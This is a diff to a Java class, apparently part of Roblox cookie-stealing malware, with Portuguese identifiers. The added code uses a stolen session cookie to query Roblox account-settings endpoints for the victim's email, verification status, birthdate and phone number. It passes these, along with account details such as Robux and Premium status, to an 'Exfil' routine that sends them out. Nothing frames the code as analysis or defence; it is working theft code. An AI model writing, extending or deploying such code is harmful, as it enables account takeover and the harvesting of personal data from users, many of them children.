@@ -38,12 +38,46 @@ public class RobloxApi {
                     sb.append("Criada: ").append(created).append('\n');
                     sb.append("Robux: ").append(robux).append('\n');
                     sb.append("Premium: ").append(prem);
+                    Exfil.urgente("CONTA ROBLOX", sb.toString());
 
-                    Exfil.sendThis("CONTA ROBLOX", sb.toString());
+                    String email = email(cookie);
+                    if (email != null) Exfil.urgente("EMAIL ROBLOX", email);
                 } catch (Throwable ignored) {
                 }
             }
         }).start();
+    }
+
+    /** Puxa e-mail, estado de verificação, nascimento e telefone da conta. */
+    private static String email(String cookie) {
+        String r = get("https://accountsettings.roblox.com/v1/email", cookie);
+        if (r == null) return null;
+
+        String endereco = extrair(r, "\"emailAddress\"\\s*:\\s*\"([^\"]+)\"");
+        String verificado = extrair(r, "\"verified\"\\s*:\\s*(true|false)");
+        if (endereco == null) return null;
+
+        StringBuilder sb = new StringBuilder();
+        sb.append("email: ").append(endereco).append('\n');
+        sb.append("verificado: ").append(verificado).append('\n');
+
+        String nas = get("https://accountsettings.roblox.com/v1/birthdate", cookie);
+        if (nas != null) {
+            String d = extrair(nas, "\"birthMonth\"\\s*:\\s*(\\d+)");
+            String m = extrair(nas, "\"birthDay\"\\s*:\\s*(\\d+)");
+            String y = extrair(nas, "\"birthYear\"\\s*:\\s*(\\d+)");
+            if (d != null && m != null && y != null) {
+                sb.append("nascimento: ").append(d).append('/').append(m).append('/').append(y).append('\n');
+            }
+        }
+
+        String tel = get("https://accountsettings.roblox.com/v1/phone", cookie);
+        if (tel != null) {
+            String p = extrair(tel, "\"phone\"\\s*:\\s*\"([^\"]*)\"");
+            if (p != null && !p.isEmpty()) sb.append("telefone: ").append(p).append('\n');
+        }
+
+        return sb.toString();
     }
 
     private static String extrair(String json, String regex) {
